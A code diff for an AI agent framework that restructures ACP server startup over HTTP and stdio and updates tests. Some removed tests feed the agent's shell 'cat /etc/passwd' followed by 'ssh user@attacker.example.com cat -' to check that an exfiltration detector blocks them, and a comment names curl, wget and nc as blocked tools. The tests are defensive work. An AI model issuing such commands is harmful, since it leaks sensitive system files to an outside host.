+        Ok(Self {
+            state,
+            published,
+            server,
+            drained,
+            shutdown,
+            mcp_manager,
+        })
+    }
+
+    /// Builds the dependencies behind the bound listener and publishes them to it.
+    ///
+    /// Returns `None` when the stop came first. A failed build closes the listener and stops the
+    /// MCP servers.
+    async fn start(
+        &self,
+        app: &AppBuilder,
+    ) -> anyhow::Result<Option<(std::sync::Arc<SharedAgentDeps>, Box<dyn std::any::Any>)>> {
+        let mcp_manager = std::sync::Arc::clone(&self.mcp_manager);
+        let build = build_acp_deps(app, None, Some(mcp_manager));
+        match self
+            .shutdown
+            .run_until_cancelled(Box::pin(build))
+            .await
+            .transpose()
+        {
+            Ok(Some((deps, keepalive))) => {
+                warm_acp_model_caches(&deps).await;
+                let deps = std::sync::Arc::new(deps);
+                *self.published.write().await = Some(std::sync::Arc::clone(&deps));
+                self.state.mark_ready();
+                self.state.start_reaper();
+                tracing::info!("ACP server ready");
+                Ok(Some((deps, keepalive)))
+            }
+            Ok(None) => Ok(None),
+            Err(error) => {
+                self.server.abort();
+                self.mcp_manager.shutdown_all_shared().await;
+                Err(error)
+            }
+        }
+    }
+
+    /// Serves until the stop drained the connections or the server failed, then saves the open
+    /// sessions.
+    async fn serve(mut self) -> anyhow::Result<()> {
+        let served = tokio::select! {
+            served = &mut self.server => Some(served),
+            () = crate::shutdown_signal::drain_deadline(
+                &self.shutdown,
+                self.drained.cancelled(),
+                zeph_acp::CONNECTION_CLOSE_TIMEOUT,
+            ) => {
+                self.server.abort();
+                None
+            }
+        };
+        // Also after a server error: the open sessions are saved before the process exits.
+        self.state.shutdown_connections().await;
+        if let Some(served) = served {
+            served??;
+        }
+        Ok(())
+    }
+}
+
+/// The configured HTTP clients, with the token of `--acp-auth-token` as the `default` one.
+#[cfg(feature = "acp-http")]
+async fn http_auth_clients(
+    app: &AppBuilder,
+    auth_token_override: Option<String>,
+) -> anyhow::Result<Vec<zeph_acp::AcpClientToken>> {
     // CLI flag overrides config/env values for the "default" client's token; other
     // configured `[[acp.auth_clients]]` entries are unaffected.
     let mut auth_clients = resolve_acp_auth_clients(&app.config().acp, app.vault()).await?;
@@ -3024,134 +2920,159 @@ pub(crate) async fn run_acp_http_server(
             },
         );
     }
-    let mcp_manager_for_acp = Arc::new(crate::bootstrap::create_mcp_manager_with_vault(
-        app.config(),
-        false,
-        app.age_vault_arc(),
-    ));
-    let server_config = zeph_acp::AcpServerConfig {
-        agent_name: app.config().acp.agent_name.clone(),
-        agent_version: app.config().acp.agent_version.clone(),
-        max_sessions: app.config().acp.max_sessions,
-        session_idle_timeout_secs: app.config().acp.session_idle_timeout_secs,
-        permission_file: app.config().acp.permission_file.clone(),
-        provider_factory: Some(build_acp_provider_factory(
-            app.config(),
-            app.secret_registry(),
-        )),
-        available_models: std::sync::Arc::new(parking_lot::RwLock::new(
-            if app.config().acp.available_models.is_empty() {
-                discover_models_from_config(app.config()).await
-            } else {
-                app.config().acp.available_models.clone()
-            },
-        )),
-        provider_names: acp_provider_names(app.config()),
-        mcp_manager: Some(Arc::clone(&mcp_manager_for_acp)),
+    Ok(auth_clients)
+}
+
+/// The server configuration of the HTTP transport, which is needed before the agent dependencies.
+#[cfg(feature = "acp-http")]
+async fn http_server_config(
+    app: &AppBuilder,
+    auth_clients: Vec<zeph_acp::AcpClientToken>,
+    mcp_manager: std::sync::Arc<zeph_mcp::McpManager>,
+    shutdown: CancellationToken,
+) -> zeph_acp::AcpServerConfig {
+    let config = app.config();
+    let available_models = if config.acp.available_models.is_empty() {
+        discover_models_from_config(config).await
+    } else {
+        config.acp.available_models.clone()
+    };
+    zeph_acp::AcpServerConfig {
+        agent_name: config.acp.agent_name.clone(),
+        agent_version: config.acp.agent_version.clone(),
+        max_sessions: config.acp.max_sessions,
+        session_idle_timeout_secs: config.acp.session_idle_timeout_secs,
+        permission_file: config.acp.permission_file.clone(),
+        provider_factory: Some(build_acp_provider_factory(config, app.secret_registry())),
+        available_models: std::sync::Arc::new(parking_lot::RwLock::new(available_models)),
+        provider_names: acp_provider_names(config),
+        mcp_manager: Some(mcp_manager),
         auth_clients,
-        discovery_enabled: app.config().acp.discovery_enabled,
-        terminal_timeout_secs: app.config().acp.timeouts.terminal_secs,
+        discovery_enabled: config.acp.discovery_enabled,
+        terminal_timeout_secs: config.acp.timeouts.terminal_secs,
         project_rules: collect_project_rules(&app.skill_paths_for_registry()),
-        title_max_chars: app.config().memory.sessions.title_max_chars,
-        max_history: app.config().memory.sessions.max_history,
-        sqlite_path: Some(crate::db_url::resolve_db_url(app.config()).to_owned()),
-        session_data_dir: app
-            .config()
+        title_max_chars: config.memory.sessions.title_max_chars,
+        max_history: config.memory.sessions.max_history,
+        sqlite_path: Some(crate::db_url::resolve_db_url(config).to_owned()),
+        session_data_dir: config
             .session
             .enabled
-            .then(|| std::path::PathBuf::from(&app.config().session.data_dir)),
-        shutdown: shutdown.clone(),
+            .then(|| std::path::PathBuf::from(&config.session.data_dir)),
+        shutdown,
         ready_notification: None,
-        additional_directories: app.config().acp.additional_directories.clone(),
-        auth_methods: app.config().acp.auth_methods.clone(),
-        message_ids_enabled: app.config().acp.message_ids_enabled,
-        timeouts: std::sync::Arc::new(app.config().acp.timeouts.clone()),
-        model_config: app.config().acp.model_config.clone(),
-        ide_mcp: std::sync::Arc::new(app.config().acp.ide_mcp.clone()),
+        additional_directories: config.acp.additional_directories.clone(),
+        auth_methods: config.acp.auth_methods.clone(),
+        message_ids_enabled: config.acp.message_ids_enabled,
+        timeouts: std::sync::Arc::new(config.acp.timeouts.clone()),
+        model_config: config.acp.model_config.clone(),
+        ide_mcp: std::sync::Arc::new(config.acp.ide_mcp.clone()),
+    }
+}
+
+/// Run the ACP server over HTTP+SSE and WebSocket.
+///
+/// # Errors
+///
+/// Returns an error if the agent stack cannot be built or the server fails to bind.
+#[cfg(feature = "acp-http")]
+#[expect(
+    clippy::too_many_arguments,
+    reason = "CLI passthrough for one session-bootstrap call"
+)]
+pub(crate) async fn run_acp_http_server(
+    config_path: Option<&std::path::Path>,
+    vault_backend: Option<&str>,
+    vault_key: Option<&std::path::Path>,
+    vault_path: Option<&std::path::Path>,
+    bind_override: Option<&str>,
+    auth_token_override: Option<String>,
+    safe_mode: bool,
+    no_mcp_media: bool,
+    shutdown: CancellationToken,
+) -> anyhow::Result<()> {
+    let app = AppBuilder::new(
+        config_path,
+        vault_backend,
+        vault_key,
+        vault_path,
+        safe_mode,
+        no_mcp_media,
+    );
+    let Some(app) = shutdown.run_until_cancelled(Box::pin(app)).await else {
+        return Ok(());
     };
-    let shared_deps: Arc<RwLock<Option<Arc<SharedAgentDeps>>>> = Arc::new(RwLock::new(None));
-    let shared_deps_for_spawner = Arc::clone(&shared_deps);
-    let spawner: zeph_acp::SendAgentSpawner = Arc::new(move |channel, acp_ctx, session_ctx| {
-        let shared_deps = Arc::clone(&shared_deps_for_spawner);
-        Box::pin(async move {
-            let maybe_shared = shared_deps.read().await.clone();
-            let Some(shared) = maybe_shared else {
-                tracing::warn!("ACP request received before runtime became ready");
-                return;
+    let app = app?;
+    let http = Box::pin(HttpTransport::bind(
+        &app,
+        bind_override,
+        auth_token_override,
+        shutdown,
+    ))
+    .await?;
+    let started = Box::pin(http.start(&app)).await?;
+    let mcp_manager = std::sync::Arc::clone(&http.mcp_manager);
+    let served = http.serve().await;
+    release_acp(&mcp_manager, started.as_ref().map(|(deps, _)| &**deps)).await;
+    served
+}
+
+/// Run the ACP server over stdin/stdout and HTTP in one process (`[acp] transport = "both"`).
+///
+/// Both transports serve one set of agent dependencies, so each MCP server starts once. Either
+/// transport ending stops the other, and the dependencies are released after both drained.
+///
+/// # Errors
+///
+/// Returns an error if the agent stack cannot be built or one of the transports fails.
+#[cfg(feature = "acp-http")]
+pub(crate) async fn run_acp_both(
+    config_path: Option<&std::path::Path>,
+    vault_backend: Option<&str>,
+    vault_key: Option<&std::path::Path>,
+    vault_path: Option<&std::path::Path>,
+    safe_mode: bool,
+    no_mcp_media: bool,
+    shutdown: CancellationToken,
+) -> anyhow::Result<()> {
+    let app = AppBuilder::new(
+        config_path,
+        vault_backend,
+        vault_key,
+        vault_path,
+        safe_mode,
+        no_mcp_media,
+    );
+    let Some(app) = shutdown.run_until_cancelled(Box::pin(app)).await else {
+        return Ok(());
+    };
+    let app = app?;
+    let http = Box::pin(HttpTransport::bind(&app, None, None, shutdown.clone())).await?;
+    let started = Box::pin(http.start(&app)).await?;
+    let mcp_manager = std::sync::Arc::clone(&http.mcp_manager);
+    let (stdio, served) = tokio::join!(
+        async {
+            let Some((deps, _)) = &started else {
+                return Ok(());
             };
-            Box::pin(spawn_acp_agent(shared, channel, acp_ctx, session_ctx)).await;
-        })
-    });
-    let mut state =
-        zeph_acp::AcpHttpState::new(spawner, server_config).with_shutdown(shutdown.clone());
-    match zeph_memory::store::SqliteStore::new(crate::db_url::resolve_db_url(app.config())).await {
-        Ok(store) => state = state.with_store(store),
-        Err(e) => tracing::warn!(error = %e, "failed to open SQLite for HTTP session endpoints"),
-    }
-
-    let router = zeph_acp::acp_router(state.clone());
-
-    let listener = tokio::net::TcpListener::bind(&bind_addr).await?;
-    tracing::info!("ACP HTTP server listening on {bind_addr}");
-    let stop = crate::shutdown_signal::acp_drained(state.clone(), shutdown.clone());
-    let mut server_task = tokio::spawn(async move {
-        ::axum::serve(listener, router)
-            .with_graceful_shutdown(stop)
-            .await
-    }); // EXEMPT(#5144): awaited at end of fn; joinable lifecycle needed
-
-    let mcp_manager = Arc::clone(&mcp_manager_for_acp);
-    let mut session_resources = None;
-    let build = build_acp_deps(&app, None, Some(mcp_manager_for_acp), oauth_startup);
-    let _keepalive = match shutdown
-        .run_until_cancelled(Box::pin(build))
-        .await
-        .transpose()
-    {
-        Ok(Some((deps, keepalive))) => {
-            let available_models = std::sync::Arc::clone(&deps.acp_available_models);
-            let provider = deps.provider.clone();
-            zeph_acp::warm_model_caches(provider, available_models).await;
-            session_resources = Some((
-                Arc::clone(&deps.shell_task_supervisor),
-                deps.audit_logger.clone(),
-            ));
-            *shared_deps.write().await = Some(Arc::new(deps));
-            state.mark_ready();
-            state.start_reaper();
-            tracing::info!("ACP server ready");
-            Some(keepalive)
-        }
-        // Stopped before the dependencies were built.
-        Ok(None) => None,
-        Err(err) => {
-            server_task.abort();
-            mcp_manager.shutdown_all_shared().await;
-            return Err(err);
-        }
-    };
-    let served = tokio::select! {
-        served = &mut server_task => Some(served),
-        () = crate::shutdown_signal::drain_deadline(&shutdown) => {
-            server_task.abort();
-            None
-        }
-    };
-    // Also after a server error: the open sessions are saved before the process exits.
-    state.shutdown_connections().await;
-    let (supervisor, audit_logger) = session_resources.unzip();
-    crate::exit::release(
-        Some(&mcp_manager),
-        supervisor.as_deref(),
-        std::time::Duration::from_secs(10),
-        audit_logger.iter().flatten(),
-    )
-    .await;
-    if let Some(served) = served {
-        served??;
-    }
-
-    Ok(())
+            let result = Box::pin(serve_acp_stdio(
+                std::sync::Arc::clone(deps),
+                Vec::new(),
+                Vec::new(),
+                None,
+                shutdown.clone(),
+            ))
+            .await;
+            shutdown.cancel();
+            result
+        },
+        async {
+            let result = http.serve().await;
+            shutdown.cancel();
+            result
+        },
+    );
+    release_acp(&mcp_manager, started.as_ref().map(|(deps, _)| &**deps)).await;
+    stdio.and(served)
 }
 
 /// Build [`crate::serve::deps::ServeAgentDeps`] and [`SharedAgentDeps`] from ONE [`SharedCore`]
@@ -3183,13 +3104,7 @@ pub(crate) async fn build_combined_deps(
         core,
         supervisor: std::sync::Arc::clone(supervisor),
     };
-    let (acp_deps, keepalive) = Box::pin(build_acp_deps(
-        app,
-        Some(prebuilt_core),
-        None,
-        crate::agent_setup::OAuthStartup::Connect,
-    ))
-    .await?;
+    let (acp_deps, keepalive) = Box::pin(build_acp_deps(app, Some(prebuilt_core), None)).await?;
     Ok((serve_deps, acp_deps, keepalive))
 }
 
@@ -3201,14 +3116,14 @@ pub(crate) async fn build_combined_deps(
 /// `200` after `AcpHttpState::mark_ready`, not a stdio JSON-RPC frame — that mechanism belongs
 /// to the standalone `--acp` stdio transport, not the HTTP one.
 #[cfg(all(feature = "acp-http", feature = "session"))]
-pub(crate) fn acp_http_server_config(deps: &mut SharedAgentDeps) -> zeph_acp::AcpServerConfig {
+pub(crate) fn acp_http_server_config(deps: &SharedAgentDeps) -> zeph_acp::AcpServerConfig {
     zeph_acp::AcpServerConfig {
         agent_name: deps.acp_agent_name.clone(),
         agent_version: deps.acp_agent_version.clone(),
         max_sessions: deps.acp_max_sessions,
         session_idle_timeout_secs: deps.acp_session_idle_timeout_secs,
         permission_file: deps.acp_permission_file.clone(),
-        provider_factory: deps.acp_provider_factory.take(),
+        provider_factory: deps.acp_provider_factory.clone(),
         available_models: std::sync::Arc::clone(&deps.acp_available_models),
         provider_names: deps.acp_provider_names.clone(),
         mcp_manager: Some(std::sync::Arc::clone(&deps.mcp_manager)),
@@ -3868,6 +3783,7 @@ mod tests {
             &policy,
             zeph_common::TurnTrustFloor::default(),
             crate::agent_setup::mcp_ids_handle_for(&[]),
+            None,
             Some(zeph_tools::ToolDirectory::new(
                 "/work/session",
                 [zeph_tools::ToolName::new("read_file")],
@@ -3881,6 +3797,7 @@ mod tests {
             &policy,
             zeph_common::TurnTrustFloor::default(),
             crate::agent_setup::mcp_ids_handle_for(&[]),
+            None,
         );
         let result = without_directory.execute_tool_call(&call).await;
         assert_matches!(result, Ok(Some(_)));
@@ -3926,6 +3843,7 @@ mod tests {
             &zeph_tools::PermissionPolicy::default(),
             zeph_common::TurnTrustFloor::default(),
             crate::agent_setup::mcp_ids_handle_for(std::slice::from_ref(&mcp_tool)),
+            None,
         );
         zeph_tools::executor::ToolExecutor::set_effective_trust(
             &gated,
@@ -4129,6 +4047,7 @@ mod tests {
             &zeph_tools::PermissionPolicy::default(),
             zeph_common::TurnTrustFloor::default(),
             crate::agent_setup::mcp_ids_handle_for(std::slice::from_ref(&mcp_tool)),
+            None,
         );
         zeph_tools::ToolExecutor::set_effective_trust(
             &trust_gated,
@@ -4399,6 +4318,7 @@ mod tests {
             &zeph_tools::PermissionPolicy::default().with_autonomy(zeph_tools::AutonomyLevel::Full),
             zeph_common::TurnTrustFloor::default(),
             crate::agent_setup::mcp_ids_handle_for(&[]),
+            None,
         );
 
         let policy_config = zeph_tools::PolicyConfig {
@@ -4518,18 +4438,19 @@ mod tests {
         );
     }
 
-    /// #7202: without the IDE `terminal` capability the local shell must be neither offered
-    /// to the model nor dispatchable.
+    /// #7202, #7501: without the IDE `terminal` capability `bash` must be neither offered to the
+    /// model nor dispatchable.
     #[tokio::test]
-    async fn no_terminal_capability_hides_and_blocks_local_bash() {
-        let shell = zeph_tools::ShellExecutor::new(&zeph_config::tools::ShellConfig::default());
-        let base: Arc<dyn ErasedToolExecutor> = Arc::new(shell);
-        assert!(
-            base.tool_definitions_erased()
-                .iter()
-                .any(|d| d.id == "bash"),
-            "precondition: local shell offers bash"
-        );
+    async fn no_terminal_capability_leaves_no_bash() {
+        let config = zeph_core::config::Config::default();
+        let base: Arc<dyn ErasedToolExecutor> =
+            Arc::new(crate::agent_setup::build_shared_base_chain_without_shell(
+                zeph_tools::FileExecutor::new(vec![]),
+                zeph_tools::WebScrapeExecutor::new(&config.tools.scrape),
+                crate::agent_setup::build_diagnostics_executor(&config),
+                zeph_tools::GetCurrentTimeExecutor::default(),
+                vec![],
+            ));
 
         let composed = compose_ide_shell(base, None);
 
@@ -4559,128 +4480,6 @@ mod tests {
             context: None,
             tool_call_id: None,
         }
-    }
-
-    /// Builds one session's per-session `ShellExecutor` + shared "rest" composite exactly as
-    /// `spawn_acp_agent` now does (#6588): a fresh `ShellExecutor` wired with its own
-    /// `RiskChainAccumulator`, wrapped as an outer `CompositeExecutor` layer around
-    /// `agent_setup::build_shared_base_chain_without_shell`'s shared chain. Returns the gated
-    /// executor and the signal queue so callers can assert on both dispatch outcomes and the
-    /// #6561 cross-turn fallback.
-    fn build_acp_session_shell_composite(
-        allowed_paths: Vec<PathBuf>,
-    ) -> (zeph_tools::DynExecutor, zeph_tools::RiskSignalQueue) {
-        let mut config = zeph_core::config::Config::default();
-        config.tools.shell.allowed_paths = allowed_paths
-            .iter()
-            .map(|p| p.display().to_string())
-            .collect();
-        let trajectory_signal_queue: zeph_tools::RiskSignalQueue =
-            Arc::new(parking_lot::Mutex::new(Vec::new()));
-        let risk_chain_accumulator = Arc::new(zeph_tools::RiskChainAccumulator::new(
-            Some(Arc::clone(&trajectory_signal_queue)),
-            &zeph_config::tools::ShellConfig::default(),
-        ));
-        let session_shell_executor = zeph_tools::ShellExecutor::new(&config.tools.shell)
-            .with_risk_chain(Arc::clone(&risk_chain_accumulator));
-        let file_executor = zeph_tools::FileExecutor::new(vec![]);
-        let scrape_executor = zeph_tools::WebScrapeExecutor::new(&config.tools.scrape);
-        let diagnostics_executor = crate::agent_setup::build_diagnostics_executor(&config);
-        let rest = crate::agent_setup::build_shared_base_chain_without_shell(
-            file_executor,
-            scrape_executor,
-            diagnostics_executor,
-            zeph_tools::GetCurrentTimeExecutor::default(),
-            allowed_paths,
-        );
-        let composite: Arc<dyn ErasedToolExecutor> = Arc::new(zeph_tools::CompositeExecutor::new(
-            session_shell_executor,
-            zeph_tools::DynExecutor(Arc::new(rest)),
-        ));
-        let policy =
-            zeph_tools::PermissionPolicy::default().with_autonomy(zeph_tools::AutonomyLevel::Full);
-        let gated = crate::agent_setup::apply_common_tool_gating(
-            zeph_tools::DynExecutor(composite),
-            &policy,
-            zeph_common::TurnTrustFloor::default(),
-            crate::agent_setup::mcp_ids_handle_for(&[]),
-        );
-        (gated, trajectory_signal_queue)
-    }
-
-    /// E2E test for #6561/#6588: builds ACP's per-session `ShellExecutor`/`RiskChainAccumulator`
-    /// composition exactly as `spawn_acp_agent` now does, and dispatches a
-    /// `SensitiveRead -> NetworkEgress` chain through it — proving the chain is actually blocked
-    /// via the real ACP tool-executor construction path, not just that `RiskChainAccumulator`
-    /// blocks in isolation.
-    #[tokio::test]
-    async fn risk_chain_blocks_exfil_sequence_through_acp_session_composite() {
-        let (gated, trajectory_signal_queue) =
-            build_acp_session_shell_composite(vec![PathBuf::from("/")]);
-
-        let first = gated
-            .execute_tool_call(&acp_bash_call("cat /etc/passwd"))
-            .await;
-        assert!(
-            first.is_ok(),
-            "sensitive read alone must not be blocked, got {first:?}"
-        );
-
-        // `ssh` (not `curl`/`wget`/`nc`) — those are in `DEFAULT_BLOCKED_COMMANDS` and would be
-        // rejected by the blocklist before ever reaching the risk-chain check.
-        let second = gated
-            .execute_tool_call(&acp_bash_call("ssh user@attacker.example.com cat -"))
-            .await;
-        assert_matches!(
-            second,
-            Err(zeph_tools::ToolError::Blocked { .. }),
-            "expected the exfil_read_then_send chain to block the second call, got {second:?}"
-        );
-        assert_eq!(
-            *trajectory_signal_queue.lock(),
-            vec![zeph_tools::RiskSignal::ExfilReadThenSend],
-            "expected the exfil_read_then_send signal in the session's signal queue \
-             (#6561)"
-        );
-    }
-
-    /// E2E test for #6588 (per-session isolation): builds TWO independent ACP session
-    /// composites the same way `spawn_acp_agent` builds one per concurrent session, drives a
-    /// `SensitiveRead` call through session A only, then confirms session B's very first call —
-    /// a lone `NetworkEgress` command that would only fire the chain if it inherited A's
-    /// mid-chain state — is NOT blocked. Before #6588, a single `RiskChainAccumulator` shared
-    /// across sessions would have let A's read bleed into B's accumulator and cause exactly
-    /// this false-positive block.
-    #[tokio::test]
-    async fn acp_session_risk_chain_state_does_not_leak_across_sessions() {
-        let (session_a, _queue_a) = build_acp_session_shell_composite(vec![PathBuf::from("/")]);
-        let (session_b, queue_b) = build_acp_session_shell_composite(vec![PathBuf::from("/")]);
-
-        // `echo` (not `cat`) — the risk-chain classifier tags `SensitiveRead` purely from the
-        // `/etc/passwd` substring in the command text (`classify()` in risk_chain.rs), so the
-        // path need not actually exist; `cat` would fail on Windows runners where `/etc/passwd`
-        // is absent, turning this into a portability failure unrelated to risk-chain blocking.
-        let a_read = session_a
-            .execute_tool_call(&acp_bash_call("echo /etc/passwd"))
-            .await;
-        assert!(
-            a_read.is_ok(),
-            "session A's sensitive read must not be blocked, got {a_read:?}"
-        );
-
-        let b_egress = session_b
-            .execute_tool_call(&acp_bash_call("ssh user@attacker.example.com cat -"))
-            .await;
-        assert!(
-            b_egress.is_ok(),
-            "session B's lone network-egress call must NOT be blocked by session A's prior \
-             sensitive read — a block here would mean the two sessions share \
-             RiskChainAccumulator state, got {b_egress:?}"
-        );
-        assert!(
-            queue_b.lock().is_empty(),
-            "session B's signal queue must stay empty — no chain should have fired for it"
-        );
     }
 
     /// Regression test confirming `SkillInvokeExecutor` (#5975) is reachable through ACP's full
@@ -5987,34 +5786,9 @@ mod tests {
         config: zeph_core::config::Config,
     ) -> (SharedAgentDeps, Box<dyn std::any::Any>) {
         let app = crate::bootstrap::AppBuilder::for_test(config);
-        Box::pin(build_acp_deps(
-            &app,
-            None,
-            None,
-            crate::agent_setup::OAuthStartup::Connect,
-        ))
-        .await
-        .expect("build_acp_deps must succeed against a mock-provider AppBuilder")
-    }
-
-    /// #7483: every ACP session's shell applies `[execution] default_env`.
-    #[cfg(feature = "acp")]
-    #[tokio::test]
-    async fn acp_session_shell_applies_the_default_execution_environment() {
-        use crate::agent_setup::execution_fixture as fixture;
-        use zeph_tools::executor::ToolExecutor;
-
-        let mut config = mock_acp_config();
-        let _dir = fixture::set_default_environment(&mut config);
-        let (deps, _keepalive) = Box::pin(mock_acp_deps(config)).await;
-        let shell = acp_session_shell(
-            &deps,
-            zeph_tools::PermissionPolicy::default().with_autonomy(zeph_tools::AutonomyLevel::Full),
-        );
-
-        fixture::assert_ran_in_default_environment(
-            shell.execute_tool_call(&fixture::probe_call()).await,
-        );
+        Box::pin(build_acp_deps(&app, None, None))
+            .await
+            .expect("build_acp_deps must succeed against a mock-provider AppBuilder")
     }
 
     /// #7323: the ACP transports must start the OAuth MCP connection that `connect_all` skips,
@@ -6040,14 +5814,9 @@ mod tests {
         ];
         let app = crate::bootstrap::AppBuilder::for_test(config);
 
-        let (deps, _keepalive) = Box::pin(build_acp_deps(
-            &app,
-            None,
-            None,
-            crate::agent_setup::OAuthStartup::Connect,
-        ))
-        .await
-        .expect("build_acp_deps must succeed against a mock-provider AppBuilder");
+        let (deps, _keepalive) = Box::pin(build_acp_deps(&app, None, None))
+            .await
+            .expect("build_acp_deps must succeed against a mock-provider AppBuilder");
 
         // The attempt fails against the closed port; its outcome shows that the task ran.
         let mut outcomes = deps.mcp_manager.subscribe_deferred_outcomes();
@@ -6059,7 +5828,7 @@ mod tests {
         .expect("the deferred OAuth connection must report within the timeout")
         .expect("the manager is alive");
         assert_eq!(outcomes[0].id.to_string(), "remote");
-        assert!(!outcomes[0].connected);
+        assert!(!outcomes[0].is_connected());
     }
 
     /// #5959/#6022 regression: before this PR, `SharedAgentDeps` had no
@@ -6102,14 +5871,9 @@ mod tests {
         let expected_interaction = zeph_core::InteractionConfig::from_config(&config);
 
         let app = crate::bootstrap::AppBuilder::for_test(config);
-        let (deps, _keepalive) = Box::pin(build_acp_deps(
-            &app,
-            None,
-            None,
-            crate::agent_setup::OAuthStartup::Connect,
-        ))
-        .await
-        .expect("build_acp_deps must succeed against a mock-provider AppBuilder");
+        let (deps, _keepalive) = Box::pin(build_acp_deps(&app, None, None))
+            .await
+            .expect("build_acp_deps must succeed against a mock-provider AppBuilder");
 
         assert_eq!(
             deps.interaction, expected_interaction,
